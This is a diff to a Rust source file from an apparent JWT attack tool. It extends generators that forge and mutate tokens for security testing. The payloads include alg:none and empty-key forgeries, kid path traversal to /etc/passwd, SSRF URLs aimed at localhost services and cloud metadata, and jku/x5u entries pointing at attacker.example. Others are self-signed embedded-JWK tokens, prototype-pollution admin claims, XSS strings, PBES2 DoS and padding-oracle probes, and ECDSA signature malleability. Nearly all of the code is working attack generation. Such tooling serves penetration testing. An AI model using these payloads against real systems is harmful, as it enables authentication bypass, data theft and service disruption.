@@ -4,6 +4,94 @@ use log::info;
 use serde_json::json;
 use zeroize::Zeroize;
 
+/// Payload categories accepted by both the library API and CLI.
+pub(crate) const PAYLOAD_TARGETS: &[&str] = &[
+    "all",
+    "none",
+    "jku",
+    "x5u",
+    "alg_confusion",
+    "kid_sql",
+    "kid_traversal",
+    "kid_predictable",
+    "x5c",
+    "x5t",
+    "x5c_signed",
+    "cty",
+    "jwk_embed",
+    "jwk_embed_ec",
+    "jwk_embed_oct",
+    "crit",
+    "b64",
+    "empty_sig",
+    "psychic",
+    "typ_confusion",
+    "alg_edge",
+    "ssrf",
+    "zip",
+    "dup_key",
+    "nested",
+    "jws_json",
+    "alg_family_swap",
+    "none_sig",
+    "header_quirks",
+    "kid_wildcard",
+    "claims_privesc",
+    "claims_exp",
+    "claims_confusion",
+    "jwe",
+    "sig_malleability",
+    "kid_injection",
+    "claim_injection",
+];
+
+/// Normalize and validate a comma-separated target list.
+pub(crate) fn parse_targets(target: Option<&str>) -> Result<std::collections::HashSet<String>> {
+    let targets: std::collections::HashSet<String> = match target {
+        Some(target) => target
+            .split(',')
+            .map(|value| value.trim().to_lowercase())
+            .filter(|value| !value.is_empty())
+            .collect(),
+        None => std::collections::HashSet::from(["all".to_string()]),
+    };
+
+    if targets.is_empty() {
+        anyhow::bail!("At least one payload target must be specified");
+    }
+
+    let mut unknown: Vec<_> = targets
+        .iter()
+        .filter(|value| !PAYLOAD_TARGETS.contains(&value.as_str()))
+        .cloned()
+        .collect();
+    if !unknown.is_empty() {
+        unknown.sort();
+        anyhow::bail!(
+            "Unknown payload target(s): {}. Supported targets: {}",
+            unknown.join(", "),
+            PAYLOAD_TARGETS.join(", ")
+        );
+    }
+
+    Ok(targets)
+}
+
+/// Reject JWS-only payload categories for encrypted-token inputs.
+pub(crate) fn validate_target_compatibility(
+    token: &str,
+    targets: &std::collections::HashSet<String>,
+) -> Result<()> {
+    if matches!(
+        crate::jwt::detect_token_type(token),
+        crate::jwt::TokenType::Jwe
+    ) && (targets.contains("all") || targets.iter().any(|target| target != "jwe"))
+    {
+        anyhow::bail!("JWE input supports only the `jwe` payload target");
+    }
+    Ok(())
+}
+
 /// The three dot-separated segments of a compact JWT, borrowed from the source string.
 struct TokenParts<'a> {
     /// base64url-encoded JOSE header (first segment).
@@ -170,6 +258,9 @@ pub fn generate_url_payload(
             format!("{}://{}{}{}", protocol, trust_domain, "Z", domain),
             format!("{protocol}://{trust_domain}@{domain}"),
             format!("{protocol}://{trust_domain}%0d%0aHost: {domain}"),
+            // Naive prefix/substring allowlists may trust these attacker hosts.
+            format!("{protocol}://{trust_domain}.{domain}"),
+            format!("{protocol}://{domain}/?trusted={trust_domain}"),
         ];
 
         for url in &bypass_urls {
@@ -325,8 +416,12 @@ pub fn generate_kid_traversal_payload(token: &str) -> Result<Vec<String>> {
         ("/dev/null", b""),
         ("../../../../../../dev/null", b""),
         ("..\\..\\..\\..\\..\\dev\\null", b""),
+        ("..%2f..%2f..%2f..%2fdev/null", b""),
+        ("..%252f..%252f..%252fdev/null", b""),
         ("file:///dev/null", b""),
         ("/var/empty/null", b""),
+        ("C:\\Windows\\win.ini", b""),
+        ("\\\\127.0.0.1\\C$\\Windows\\win.ini", b""),
         // Plain read-attempts — sig won't verify but exposes path-traversal/LFI behavior
         ("../../../../../../etc/passwd", b""),
         ("/etc/passwd", b""),
@@ -360,9 +455,17 @@ pub fn generate_crit_payload(token: &str) -> Result<Vec<String>> {
     let variants: Vec<serde_json::Value> = vec![
         json!({ "alg": "HS256", "typ": "JWT", "crit": ["b64"], "b64": false }),
         json!({ "alg": "HS256", "typ": "JWT", "crit": ["x-custom"], "x-custom": "bypass" }),
+        // Listed critical parameters must also be present in the header.
+        json!({ "alg": "HS256", "typ": "JWT", "crit": ["x-missing"] }),
         json!({ "alg": "none", "typ": "JWT", "crit": ["alg"] }),
         // Empty crit — some libs misparse and skip signature validation
         json!({ "alg": "HS256", "typ": "JWT", "crit": [] }),
+        // Invalid crit types — RFC 7515 requires an array of strings.
+        json!({ "alg": "HS256", "typ": "JWT", "crit": "b64" }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": serde_json::Value::Null }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": { "name": "b64" } }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": [null] }),
+        json!({ "alg": "HS256", "typ": "JWT", "crit": ["b64", "b64"] }),
     ];
 
     let mut payloads = Vec::with_capacity(variants.len());
@@ -375,7 +478,8 @@ pub fn generate_crit_payload(token: &str) -> Result<Vec<String>> {
 
 /// Generate RFC 7797 unencoded payload (`b64: false`) attack payloads.
 pub fn generate_b64_payload(token: &str) -> Result<Vec<String>> {
-    let claims_part = extract_claims_part(token)?;
+    let TokenParts { claims_part, .. } = split_token(token)?;
+    let raw_payload = String::from_utf8(general_purpose::URL_SAFE_NO_PAD.decode(claims_part)?)?;
 
     let variants: Vec<serde_json::Value> = vec![
         json!({ "alg": "HS256", "typ": "JWT", "b64": false, "crit": ["b64"] }),
@@ -388,6 +492,25 @@ pub fn generate_b64_payload(token: &str) -> Result<Vec<String>> {
     for header in variants {
         payloads.push(encode_header_with_claims(&header, claims_part)?);
     }
+
+    // RFC 7797 signs the UTF-8 payload bytes directly, rather than its
+    // base64url representation. JSON serialization can carry periods safely;
+    // compact serialization cannot because `.` separates its three parts.
+    let protected = json!({ "alg": "HS256", "typ": "JWT", "b64": false, "crit": ["b64"] });
+    let protected_b64 =
+        general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&protected)?.as_bytes());
+    let signing_input = format!("{protected_b64}.{raw_payload}");
+    let signature = sign_hmac(&signing_input, b"", "HS256")?;
+    payloads.push(serde_json::to_string(&json!({
+        "protected": protected_b64.clone(),
+        "payload": raw_payload.clone(),
+        "signature": signature.clone(),
+    }))?);
+
+    if !raw_payload.contains('.') {
+        payloads.push(format!("{signing_input}.{signature}"));
+    }
+
     info!("Generated b64 (RFC 7797) bypass payloads");
     Ok(payloads)
 }
@@ -469,8 +592,50 @@ pub fn generate_x5c_payload(token: &str) -> Result<Vec<String>> {
         })
         .collect();
 
+    let mut payloads = payloads?;
+    for x5c in [
+        serde_json::Value::Null,
+        json!("%%%"),
+        json!({ "certificate": "MIIC" }),
+        json!(0),
+        json!([]),
+        json!([""]),
+        json!([42]),
+    ] {
+        let header = json!({ "alg": "RS256", "typ": "JWT", "x5c": x5c });
+        payloads.push(encode_header_with_claims(&header, claims_part)?);
+    }
+
     info!("Generated x5c header injection payloads");
 
+    Ok(payloads)
+}
+
+/// Generate X.509 certificate-thumbprint (`x5t` / `x5t#S256`) key-selection probes.
+pub fn generate_x5t_payload(token: &str) -> Result<Vec<String>> {
+    let claims_part = extract_claims_part(token)?;
+    let sha1_thumbprint = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 20]);
+    let sha256_thumbprint = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 32]);
+
+    let variants = [
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": sha1_thumbprint }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t#S256": sha256_thumbprint }),
+        json!({
+            "alg": "RS256",
+            "typ": "JWT",
+            "x5t": sha1_thumbprint,
+            "x5t#S256": sha256_thumbprint,
+        }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": serde_json::Value::Null }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t#S256": 0 }),
+        json!({ "alg": "RS256", "typ": "JWT", "x5t": [sha1_thumbprint] }),
+    ];
+
+    let payloads = variants
+        .iter()
+        .map(|header| encode_header_with_claims(header, claims_part))
+        .collect();
+    info!("Generated x5t/x5t#S256 certificate-thumbprint probes");
     payloads
 }
 
@@ -541,6 +706,11 @@ pub fn generate_x5c_signed_payload(token: &str) -> Result<String> {
     let cert = builder.build();
     let cert_der = cert.to_der()?;
 
+    let x5t = general_purpose::URL_SAFE_NO_PAD
+        .encode(openssl::hash::hash(MessageDigest::sha1(), &cert_der)?);
+    let x5t_sha256 = general_purpose::URL_SAFE_NO_PAD
+        .encode(openssl::hash::hash(MessageDigest::sha256(), &cert_der)?);
+
     // RFC 7515 §4.1.6: x5c values are standard base64, not URL-safe base64.
     let cert_b64 = base64::engine::general_purpose::STANDARD.encode(&cert_der);
 
@@ -548,6 +718,8 @@ pub fn generate_x5c_signed_payload(token: &str) -> Result<String> {
         "alg": "RS256",
         "typ": "JWT",
         "x5c": [cert_b64],
+        "x5t": x5t,
+        "x5t#S256": x5t_sha256,
     });
 
     let input = build_signing_input(&header, claims_part)?;
@@ -603,6 +775,10 @@ pub fn generate_typ_confusion_payload(token: &str) -> Result<Vec<String>> {
         (Some("JOSE"), "HS256"),
         (Some("JOSE+JSON"), "HS256"),
         (Some("application/jwt"), "HS256"),
+        (Some("application/at+jwt"), "HS256"),
+        (Some("application/id-token+jwt"), "HS256"),
+        (Some("application/secevent+jwt"), "HS256"),
+        (Some("application/jwt;charset=utf-8"), "HS256"),
         (Some("jwt"), "HS256"),         // lowercase
         (Some("JWT\u{0000}"), "HS256"), // trailing NUL
     ];
@@ -621,15 +797,20 @@ pub fn generate_typ_confusion_payload(token: &str) -> Result<Vec<String>> {
 
 /// Generate `alg` edge-value header payloads.
 ///
-/// Probes parser quirks: empty, null, whitespace-padded, mixed-case, array
-/// forms. Each header is emitted unsigned (header.payload) because the
-/// interesting behaviour is the parser's interpretation of `alg`.
+/// Probes parser quirks: missing, empty, null, boolean, numeric, object,
+/// whitespace-padded, mixed-case, and array forms. Each header is emitted
+/// unsigned (header.payload) because the interesting behaviour is the
+/// parser's interpretation of `alg`.
 pub fn generate_alg_edge_payload(token: &str) -> Result<Vec<String>> {
     let claims_part = extract_claims_part(token)?;
 
     let variants: Vec<serde_json::Value> = vec![
+        json!({ "typ": "JWT" }),
         json!({ "alg": "",        "typ": "JWT" }),
         json!({ "alg": serde_json::Value::Null, "typ": "JWT" }),
+        json!({ "alg": false, "typ": "JWT" }),
+        json!({ "alg": 0, "typ": "JWT" }),
+        json!({ "alg": { "name": "HS256" }, "typ": "JWT" }),
         json!({ "alg": " HS256 ", "typ": "JWT" }),
         json!({ "alg": "\tHS256", "typ": "JWT" }),
         json!({ "alg": "hs256",   "typ": "JWT" }),
@@ -663,12 +844,21 @@ fn ssrf_probe_urls() -> &'static [&'static str] {
         "http://127.0.0.1:6379/",
         "http://localhost:11211/",
         "http://127.0.0.1:80/",
+        // Alternate numeric IPv4 forms accepted by some URL stacks.
+        "http://2130706433/",
+        "http://0177.0.0.1/",
+        "http://0x7f000001/",
+        "http://127.1/",
         // Schemes
         "file:///etc/passwd",
         "gopher://127.0.0.1:6379/_INFO%0d%0a",
         // DNS rebind / shorthand
         "http://[::1]/",
+        "http://[::ffff:127.0.0.1]/",
+        "http://[::ffff:7f00:1]/",
+        "http://[fe80::1%25eth0]/",
         "http://0.0.0.0/",
+        "http://metadata.google.internal./computeMetadata/v1/",
     ]
 }
 
@@ -790,6 +980,9 @@ pub fn generate_duplicate_key_payload(token: &str) -> Result<Vec<String>> {
         r#"{"alg":"none","alg":"HS256","typ":"JWT"}"#,
         r#"{"alg":"HS256","typ":"JWT","typ":"JOSE"}"#,
         r#"{"typ":"JWT","alg":"HS256","kid":"a","kid":"b"}"#,
+        r#"{"alg":"HS256","crit":["b64"],"crit":["x-custom"],"b64":false,"x-custom":"probe"}"#,
+        r#"{"alg":"HS256","jku":"https://trusted.example/jwks","jku":"https://attacker.example/jwks"}"#,
+        r#"{"alg":"RS256","x5u":"https://trusted.example/cert.pem","x5u":"https://attacker.example/cert.pem"}"#,
     ];
 
     let mut payloads = Vec::with_capacity(raw_headers.len() * 2);
@@ -927,6 +1120,31 @@ pub fn generate_jwk_embed_ec_payload(token: &str) -> Result<String> {
     Ok(format!("{input}.{sig_b64}"))
 }
 
+/// Generate an HS256 JWT whose symmetric verification key is embedded as an `oct` JWK.
+pub fn generate_jwk_embed_oct_payload(token: &str) -> Result<String> {
+    let claims_part = extract_claims_part(token)?;
+    let mut secret = [0u8; 32];
+    openssl::rand::rand_bytes(&mut secret)?;
+    let key_b64 = general_purpose::URL_SAFE_NO_PAD.encode(secret);
+    let jwk = json!({
+        "kty": "oct",
+        "use": "sig",
+        "alg": "HS256",
+        "k": key_b64,
+    });
+    let header = json!({
+        "alg": "HS256",
+        "typ": "JWT",
+        "jwk": jwk,
+    });
+    let input = build_signing_input(&header, claims_part)?;
+    let token = sign_hs256(&input, &secret);
+    secret.zeroize();
+
+    info!("Generated oct JWK-embedded HS256 payload (signed with embedded key)");
+    Ok(token)
+}
+
 /// Emit the token in **JWS Flattened JSON Serialization** form.
 ///
 /// RFC 7515 §7.2.2 defines `{"protected":..., "payload":..., "signature":...}`
@@ -935,8 +1153,9 @@ pub fn generate_jwk_embed_ec_payload(token: &str) -> Result<String> {
 /// validation paths. Three variants: passthrough of the original parts, a
 /// downgrade where `protected` carries `alg: none` (signature kept as the
 /// original bytes, which a `none`-honouring lib will not actually verify),
-/// and a Flattened variant that adds an unprotected `header` with `alg: none`
-/// alongside the original `protected` header.
+/// a Flattened variant that adds an unprotected `header` with `alg: none`
+/// alongside the original `protected` header, and General JSON Serialization
+/// variants with one or multiple signature entries.
 pub fn generate_jws_json_payload(token: &str) -> Result<Vec<String>> {
     let TokenParts {
         header_b64: original_header,
@@ -969,7 +1188,7 @@ pub fn generate_jws_json_payload(token: &str) -> Result<Vec<String>> {
         .unwrap(),
     );
 
-    // General serialization variant with an unprotected header carrying alg=none.
+    // Flattened serialization with conflicting protected/unprotected alg values.
     payloads.push(
         serde_json::to_string(&json!({
             "protected": original_header,
@@ -980,7 +1199,38 @@ pub fn generate_jws_json_payload(token: &str) -> Result<Vec<String>> {
         .unwrap(),
     );
 
-    info!("Generated JWS Flattened JSON serialization payloads");
+    // General JWS JSON Serialization with a single signature entry.
+    payloads.push(
+        serde_json::to_string(&json!({
+            "payload": claims_part,
+            "signatures": [{
+                "protected": original_header,
+                "signature": original_sig,
+            }],
+        }))
+        .unwrap(),
+    );
+
+    // Multi-signature form: retain the source signature and add an alg=none
+    // signature to probe how a verifier handles mixed-signature policies.
+    payloads.push(
+        serde_json::to_string(&json!({
+            "payload": claims_part,
+            "signatures": [
+                {
+                    "protected": original_header,
+                    "signature": original_sig,
+                },
+                {
+                    "protected": none_b64,
+                    "signature": "",
+                },
+            ],
+        }))
+        .unwrap(),
+    );
+
+    info!("Generated JWS Flattened and General JSON serialization payloads");
     Ok(payloads)
 }
 
@@ -1017,6 +1267,7 @@ pub fn generate_alg_family_swap_payload(token: &str) -> Result<Vec<String>> {
         "ES256" => &["ES384", "ES512", "ES256K"],
         "ES384" => &["ES256", "ES512", "ES256K"],
         "ES512" => &["ES256", "ES384", "ES256K"],
+        "ES256K" => &["ES256", "ES384", "ES512"],
         // For HMAC sources, swap within HMAC family — useful for hash-size confusion.
         "HS256" => &["HS384", "HS512"],
         "HS384" => &["HS256", "HS512"],
@@ -1112,6 +1363,24 @@ pub fn generate_header_quirks_payload(token: &str) -> Result<Vec<String>> {
         // HS256-signed with empty secret.
         let signing = format!("{header_b64}.{claims_part}");
         payloads.push(sign_hs256(&signing, b""));
+
+        // Some decoders accept padded base64url segments even though compact
+        // JWS requires the unpadded representation.
+        let padded_header = general_purpose::URL_SAFE.encode(raw);
+        payloads.push(format!("{padded_header}.{claims_part}.{original_sig}"));
+    }
+
+    if let Ok(claims_bytes) = general_purpose::URL_SAFE_NO_PAD.decode(claims_part) {
+        let padded_claims = general_purpose::URL_SAFE.encode(claims_bytes);
+        payloads.push(format!("{original_header}.{padded_claims}.{original_sig}"));
+    }
+    if !original_sig.is_empty() {
+        if let Ok(signature_bytes) = general_purpose::URL_SAFE_NO_PAD.decode(original_sig) {
+            let padded_signature = general_purpose::URL_SAFE.encode(signature_bytes);
+            payloads.push(format!(
+                "{original_header}.{claims_part}.{padded_signature}"
+            ));
+        }
     }
 
     // 4th-segment trailing garbage on the original token.
@@ -1218,6 +1487,11 @@ pub fn generate_claims_privesc_payload(token: &str) -> Result<Vec<String>> {
         ("permissions", json!(["*"])),
         ("user_type", json!("admin")),
         ("userType", json!("admin")),
+        ("__proto__", json!({ "admin": true, "isAdmin": true })),
+        (
+            "constructor",
+            json!({ "prototype": { "admin": true, "isAdmin": true } }),
+        ),
     ];
 
     let mut payloads = Vec::with_capacity(escalations.len());
@@ -1278,6 +1552,21 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
     }
     {
         let mut c = base.clone();
+        c.insert("exp".into(), serde_json::Value::Null);
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("exp".into(), json!(true));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    for value in [json!([]), json!({ "seconds": far_future })] {
+        let mut c = base.clone();
+        c.insert("exp".into(), value);
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
         c.remove("nbf");
         payloads.push(none_token_from_claims(&c)?);
     }
@@ -1287,10 +1576,40 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
         c.insert("nbf".into(), json!(0));
         payloads.push(none_token_from_claims(&c)?);
     }
+    {
+        let mut c = base.clone();
+        c.insert("nbf".into(), json!(far_future));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("nbf".into(), json!("0"));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    for value in [serde_json::Value::Null, json!(true), json!([]), json!({})] {
+        let mut c = base.clone();
+        c.insert("nbf".into(), value);
+        payloads.push(none_token_from_claims(&c)?);
+    }
     // iat far in the future.
     {
         let mut c = base.clone();
         c.insert("iat".into(), json!(far_future));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.insert("iat".into(), json!(far_future.to_string()));
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    {
+        let mut c = base.clone();
+        c.remove("iat");
+        payloads.push(none_token_from_claims(&c)?);
+    }
+    for value in [serde_json::Value::Null, json!(true), json!(-1), json!([])] {
+        let mut c = base.clone();
+        c.insert("iat".into(), value);
         payloads.push(none_token_from_claims(&c)?);
     }
 
@@ -1302,10 +1621,9 @@ pub fn generate_claims_exp_payload(token: &str) -> Result<Vec<String>> {
 ///
 /// Swaps `aud` between string and array forms, injects a wildcard, toggles
 /// `iss`, and type-juggles `sub` — useful against cross-service token reuse
-/// and authorization checks that trust these claims. Also emits a raw
-/// duplicate-key claims body (`"role":"user","role":"admin"`) to probe parser
-/// divergence in the payload segment (mirrors the header-level `dup_key`
-/// attack). Emitted as `alg:none`.
+/// and authorization checks that trust these claims. Also emits raw
+/// duplicate-key claims bodies for role and identity fields to probe parser
+/// divergence in the payload segment. Emitted as `alg:none`.
 pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
     let base = extract_claims_map(token)?;
     let mut payloads = Vec::new();
@@ -1367,22 +1685,25 @@ pub fn generate_claims_confusion_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(none_token_from_claims(&c)?);
     }
 
-    // --- raw duplicate-key claims body ---
-    {
-        let header = json!({ "alg": "none", "typ": "JWT" });
-        let header_b64 =
-            general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&header)?.as_bytes());
-        let inner = serde_json::to_string(&serde_json::Value::Object(base.clone()))?;
-        let dup = if base.is_empty() {
-            r#"{"role":"user","role":"admin"}"#.to_string()
-        } else {
-            // Strip the trailing '}' and append duplicate role keys.
-            format!(
-                "{},\"role\":\"user\",\"role\":\"admin\"}}",
-                &inner[..inner.len() - 1]
-            )
-        };
-        let claims_b64 = general_purpose::URL_SAFE_NO_PAD.encode(dup.as_bytes());
+    // --- duplicate-key claims bodies ---
+    let header = json!({ "alg": "none", "typ": "JWT" });
+    let header_b64 =
+        general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&header)?.as_bytes());
+    let inner = serde_json::to_string(&serde_json::Value::Object(base.clone()))?;
+    let prefix = &inner[..inner.len() - 1];
+    let separator = if base.is_empty() { "" } else { "," };
+    for (claim, first, second) in [
+        ("role", json!("user"), json!("admin")),
+        ("aud", json!("service-a"), json!("service-b")),
+        ("iss", json!("trusted-issuer"), json!("attacker-issuer")),
+        ("sub", json!("user"), json!("admin")),
+    ] {
+        let claim_json = serde_json::to_string(claim)?;
+        let first_json = serde_json::to_string(&first)?;
+        let second_json = serde_json::to_string(&second)?;
+        let raw_claims =
+            format!("{prefix}{separator}{claim_json}:{first_json},{claim_json}:{second_json}}}");
+        let claims_b64 = general_purpose::URL_SAFE_NO_PAD.encode(raw_claims.as_bytes());
         payloads.push(format!("{header_b64}.{claims_b64}"));
     }
 
@@ -1400,9 +1721,25 @@ fn jwe_probe_token(
     encrypted_key: &str,
     ciphertext: &str,
 ) -> Result<String> {
+    let (iv_len, tag_len) = match protected.get("enc").and_then(serde_json::Value::as_str) {
+        Some("A128CBC-HS256") => (16, 16),
+        Some("A192CBC-HS384") => (16, 24),
+        Some("A256CBC-HS512") => (16, 32),
+        _ => (12, 16),
+    };
+    jwe_probe_token_with_lengths(protected, encrypted_key, ciphertext, iv_len, tag_len)
+}
+
+fn jwe_probe_token_with_lengths(
+    protected: &serde_json::Value,
+    encrypted_key: &str,
+    ciphertext: &str,
+    iv_len: usize,
+    tag_len: usize,
+) -> Result<String> {
     let ph = general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(protected)?.as_bytes());
-    let iv = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 12]);
-    let tag = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 16]);
+    let iv = general_purpose::URL_SAFE_NO_PAD.encode(vec![0u8; iv_len]);
+    let tag = general_purpose::URL_SAFE_NO_PAD.encode(vec![0u8; tag_len]);
     Ok(format!("{ph}.{encrypted_key}.{iv}.{ciphertext}.{tag}"))
 }
 
@@ -1422,7 +1759,15 @@ fn jwe_probe_token(
 /// and `iv`/`tag` are zero-filled. Interpret results by the server's response
 /// (500 vs 400, latency spikes for `p2c`), not by successful decryption.
 pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
-    let claims_ct = extract_claims_part(token)?; // placeholder ciphertext
+    let token_parts: Vec<&str> = token.split('.').collect();
+    let is_compact_jwe = token_parts.len() == 5;
+    // Reuse actual ciphertext when the source is a compact JWE. For JWS input,
+    // the payload segment is only a shape placeholder for the JWE probes.
+    let claims_ct = if is_compact_jwe {
+        token_parts[3]
+    } else {
+        extract_claims_part(token)?
+    };
     let dummy_ek = general_purpose::URL_SAFE_NO_PAD.encode([0u8; 32]);
     // Fixed PBES2 salt placeholder (real attacks vary this; DoS only needs p2c).
     let p2s = general_purpose::URL_SAFE_NO_PAD.encode([0x13u8; 16]);
@@ -1440,8 +1785,79 @@ pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(jwe_probe_token(&header, &dummy_ek, claims_ct)?);
     }
 
+    // PBES2 parameter type/range confusion. RFC 7518 requires `p2c` to be a
+    // positive integer and `p2s` to be a base64url-encoded salt.
+    for p2c in [
+        json!(0),
+        json!(-1),
+        json!(1.5),
+        json!("1000000"),
+        json!(null),
+    ] {
+        let header = json!({
+            "alg": "PBES2-HS256+A128KW",
+            "enc": "A128GCM",
+            "p2s": p2s,
+            "p2c": p2c,
+        });
+        payloads.push(jwe_probe_token(&header, &dummy_ek, claims_ct)?);
+    }
+    for p2s in [json!(""), json!("%%%"), json!(null), json!(16)] {
+        let header = json!({
+            "alg": "PBES2-HS256+A128KW",
+            "enc": "A128GCM",
+            "p2s": p2s,
+            "p2c": 1,
+        });
+        payloads.push(jwe_probe_token(&header, &dummy_ek, claims_ct)?);
+    }
+
+    // Malformed or unsupported content-encryption identifiers and types.
+    for enc in [
+        serde_json::Value::Null,
+        json!(false),
+        json!(0),
+        json!("A128GCM "),
+        json!([]),
+        json!({}),
+    ] {
+        let header = json!({ "alg": "dir", "enc": enc });
+        payloads.push(jwe_probe_token(&header, "", claims_ct)?);
+    }
+    payloads.push(jwe_probe_token(&json!({ "alg": "dir" }), "", claims_ct)?);
+
+    // AES-GCM segment boundary checks: the standard IV is 12 bytes and the
+    // authentication tag is 16 bytes. Keep the protected header valid while
+    // varying one compact segment at a time.
+    let gcm_header = json!({ "alg": "dir", "enc": "A256GCM" });
+    for iv_len in [0, 1, 8, 16] {
+        payloads.push(jwe_probe_token_with_lengths(
+            &gcm_header,
+            "",
+            claims_ct,
+            iv_len,
+            16,
+        )?);
+    }
+    for tag_len in [0, 8, 12, 32] {
+        payloads.push(jwe_probe_token_with_lengths(
+            &gcm_header,
+            "",
+            claims_ct,
+            12,
+            tag_len,
+        )?);
+    }
+
     // --- alg:dir direct-key confusion (empty encrypted_key segment) ---
-    for enc in ["A128GCM", "A256GCM", "A128CBC-HS256"] {
+    for enc in [
+        "A128GCM",
+        "A192GCM",
+        "A256GCM",
+        "A128CBC-HS256",
+        "A192CBC-HS384",
+        "A256CBC-HS512",
+    ] {
         let header = json!({ "alg": "dir", "enc": enc });
         payloads.push(jwe_probe_token(&header, "", claims_ct)?);
     }
@@ -1467,6 +1883,18 @@ pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
     let epk = json!({ "kty": "EC", "crv": "P-256", "x": bad_x, "y": bad_y });
     let header = json!({ "alg": "ECDH-ES", "enc": "A128GCM", "epk": epk });
     payloads.push(jwe_probe_token(&header, "", claims_ct)?);
+    for epk in [
+        json!({ "kty": "EC", "crv": "P-256", "x": bad_x }),
+        json!({ "kty": "EC", "crv": "P-256", "y": bad_y }),
+        json!({ "kty": "RSA", "crv": "P-256", "x": bad_x, "y": bad_y }),
+        json!({ "kty": "EC", "crv": "P-384", "x": bad_x, "y": bad_y }),
+        json!({ "kty": "EC", "crv": "P-256", "x": 0, "y": false }),
+        json!("invalid"),
+        json!({}),
+    ] {
+        let header = json!({ "alg": "ECDH-ES", "enc": "A128GCM", "epk": epk });
+        payloads.push(jwe_probe_token(&header, "", claims_ct)?);
+    }
 
     // --- JWS/JWE type confusion: a 3-part JWS carrying an `enc` header ---
     {
@@ -1476,12 +1904,22 @@ pub fn generate_jwe_probe_payload(token: &str) -> Result<Vec<String>> {
         payloads.push(format!("{hb}.{claims_ct}."));
     }
 
-    info!("Generated JWE header-confusion / PBES2 DoS probe payloads");
+    // For an actual CBC-encrypted input, add ciphertext and IV mutations from
+    // the dedicated JWE probe module. GCM and JWS inputs are left unchanged.
+    if is_compact_jwe {
+        if let Ok(mut oracle_probes) = crate::jwe_attacks::generate_padding_oracle_payloads(token) {
+            payloads.append(&mut oracle_probes);
+        }
+    }
+
+    info!("Generated JWE header, PBES2, and applicable CBC-oracle probe payloads");
     Ok(payloads)
 }
 
 // NIST curve group orders (n), big-endian hex — constant per curve.
 const P256_ORDER_HEX: &str = "FFFFFFFF00000000FFFFFFFFFFFFFFFFBCE6FAADA7179E84F3B9CAC2FC632551";
+const SECP256K1_ORDER_HEX: &str =
+    "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFEBAAEDCE6AF48A03BBFD25E8CD0364141";
 const P384_ORDER_HEX: &str = "FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFC7634D81F4372DDF581A0DB248B0A77AECEC196ACCC52973";
 const P521_ORDER_HEX: &str = "01FFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFFA51868783BF2F966B7FCC0148F709A5D03BB5C9B8899C47AEBB6FB71E91386409";
 
@@ -1498,7 +1936,7 @@ fn left_pad_to(mut bytes: Vec<u8>, size: usize) -> Vec<u8> {
 
 /// Generate signature malleability / structural signature probe payloads.
 ///
-/// For **ECDSA** tokens (ES256/384/512) this produces a genuinely valid
+/// For **ECDSA** tokens (ES256/384/512 and ES256K) this produces a genuinely valid
 /// alternative signature via the classic `s' = n - s` high-S malleability:
 /// verifiers that don't enforce low-S (e.g. OpenSSL's default `ECDSA_verify`,
 /// unlike ring) accept it for the *same* message. It also emits a DER-encoded
@@ -1519,10 +1957,11 @@ pub fn generate_sig_malleability_payload(token: &str) -> Result<Vec<String>> {
     let mut payloads = Vec::new();
 
     // --- ECDSA high-S malleability + DER-encoding variants ---
-    if matches!(alg.as_str(), "ES256" | "ES384" | "ES512") {
+    if matches!(alg.as_str(), "ES256" | "ES256K" | "ES384" | "ES512") {
         if let Ok(sig) = general_purpose::URL_SAFE_NO_PAD.decode(sig_b64) {
             let (order_hex, comp) = match alg.as_str() {
                 "ES256" => (P256_ORDER_HEX, 32usize),
+                "ES256K" => (SECP256K1_ORDER_HEX, 32),
                 "ES384" => (P384_ORDER_HEX, 48),
                 _ => (P521_ORDER_HEX, 66),
             };
@@ -1660,6 +2099,23 @@ pub fn generate_kid_injection_payload(token: &str) -> Result<Vec<String>> {
 pub fn generate_claim_injection_payload(token: &str) -> Result<Vec<String>> {
     let base = extract_claims_map(token)?;
 
+    fn replace_strings(value: &mut serde_json::Value, injection: &str) {
+        match value {
+            serde_json::Value::String(_) => *value = json!(injection),
+            serde_json::Value::Array(values) => {
+                for value in values {
+                    replace_strings(value, injection);
+                }
+            }
+            serde_json::Value::Object(values) => {
+                for value in values.values_mut() {
+                    replace_strings(value, injection);
+                }
+            }
+            _ => {}
+        }
+    }
+
     let injections = [
         "<script>alert(1)</script>",
         "\"><img src=x onerror=alert(1)>",
@@ -1678,9 +2134,7 @@ pub fn generate_claim_injection_payload(token: &str) -> Result<Vec<String>> {
     for inj in injections {
         let mut c = base.clone();
         for v in c.values_mut() {
-            if v.is_string() {
-                *v = json!(inj);
-            }
